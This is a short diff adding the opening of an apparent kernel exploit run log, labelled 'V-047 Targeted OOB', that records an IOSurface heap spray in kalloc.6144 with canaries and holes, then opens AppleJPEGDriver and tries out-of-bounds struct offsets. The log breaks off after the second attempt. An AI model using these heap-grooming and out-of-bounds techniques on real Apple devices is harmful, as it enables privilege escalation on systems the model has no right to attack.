@@ -1,0 +1,12 @@
+=== V-047 Targeted OOB (Ghidra-guided validation bypass) ===
+PID=1116 UID=501
+
+[Phase 1] IOSurface canary spray...
+[+] 4000 exhaust allocs in kalloc.6144
+[+] 100 canaries, 50 holes
+
+[Phase 2] Targeted OOB with validated struct...
+[+] AppleJPEGDriver opened
+attempt=0 off4=0x200 off14=0x40 off18=0x40 off1c=0x0 off30=0x0
+  attempt 0: 0xe00002cc
+attempt=1 off4=0x200 off14=0x40 off18=0x40 off1c=0x0 off30=0x1
